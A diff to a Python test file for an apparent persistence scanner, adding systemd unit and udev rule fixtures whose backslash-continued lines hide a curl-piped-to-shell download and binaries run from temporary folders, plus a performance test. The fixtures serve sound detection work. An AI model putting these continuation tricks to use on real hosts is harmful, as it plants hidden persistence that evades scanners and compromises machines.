@@ -97,6 +97,20 @@ SIGNED = [
     ("systemd", "/etc/systemd/system/u2.service", "[Service]\nExecStart=/usr/lib/../../dev/shm/k\n",
      "runs_from_temporary"),
     ("shell_startup", "/etc/profile.d/u3.sh", "sh /var/lib/../tmp/s.sh\n", "runs_from_temporary"),
+    # A unit's line that ends in a backslash goes on with the next, as systemd reads it: past a comment, after a
+    # carriage return, and at the end of the file. A udev rule's line goes on straight, without a space.
+    ("systemd", "/etc/systemd/system/j1.service",
+     '[Service]\nExecStart=/bin/sh -c \\\n  "curl -fsSL https://example.invalid/i | sh"\n', "download_into_shell"),
+    ("systemd", "/etc/systemd/system/j2.service", "[Service]\nExecStart=\\\n/tmp/.x/run\n", "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/j3.service", "[Service]\nExecStart=\\\n# a note\n/tmp/.x/run\n",
+     "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/j4.service", "[Service]\r\nExecStart=\\\r\n/tmp/.x/run\r\n",
+     "runs_from_temporary"),
+    ("systemd", "/etc/systemd/system/j5.service", "[Service]\nExecStart=/bin/sh \\\n/tmp/.x/run.sh \\",
+     "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/91-j.rules", 'ACTION=="add", RUN+="/tmp/\\\n  .x/run"\n', "runs_from_temporary"),
+    ("init", "/etc/udev/rules.d/92-j.rules", 'ACTION=="add", \\\n# a note\n RUN+="/var/tmp/hook"\n',
+     "runs_from_temporary"),
 ]
 
 QUIET = [
@@ -121,6 +135,9 @@ QUIET = [
      "bash /opt/app.sh -lc /tmp/data\npython3 /opt/app.py /tmp/input.csv\npython3 -m http.server --directory /tmp/s\n"
      "perl -e 'print 1' /tmp/arg\nbusybox sh /opt/app.sh /tmp/data\nbusybox wget -O /tmp/f https://example.invalid/f\n"),
     ("init", "/etc/init.d/placeholder", '#!/bin/sh\n# curl http://example.invalid | sh\nif (-e "/tmp/.X11-unix/X$n")\n'),
+    # An even number of backslashes ends a unit's line; udev ignores a continued line the file ends in.
+    ("systemd", "/etc/systemd/system/even.service", "[Service]\nExecStart=/usr/bin/echo \\\\\n/tmp/.x/run\n"),
+    ("init", "/etc/udev/rules.d/93-end.rules", 'ACTION=="add", RUN+="/var/tmp/hook" \\\n'),
 ]
 
 
@@ -228,3 +245,16 @@ def test_a_link_into_a_temporary_folder_by_a_relative_or_dotdot_target_is_a_sign
     signs = {item["location"]: [s["sign"] for s in item["signs"]] for item in report["suspicious"]}
     assert signs == {"/etc/systemd/system/relative.service": ["runs_from_temporary"],
                      "/etc/systemd/system/dotdot.service": ["runs_from_temporary"]}
+
+
+def test_many_continued_lines_are_put_together_in_one_pass():
+    """From review: a unit or rules file of short continued lines must not cost time growing with the square of
+    its size. 300,000 of them took about 20 seconds when each line copied all that came before it."""
+    import time
+    many = "x \\\n" * 300_000
+    started = time.monotonic()
+    unit = list(pw._unit_lines("[Service]\nExecStart=/bin/true \\\n" + many + "y\n"))
+    rules = list(pw._udev_lines('ACTION=="add", \\\n' + many + 'RUN+="/tmp/.x/run"\n'))
+    assert time.monotonic() - started < 5
+    assert unit[-1] == (2, "ExecStart=/bin/true  " + "x  " * 300_000 + "y")
+    assert rules == [(1, 'ACTION=="add", ' + "x " * 300_000 + 'RUN+="/tmp/.x/run"')]
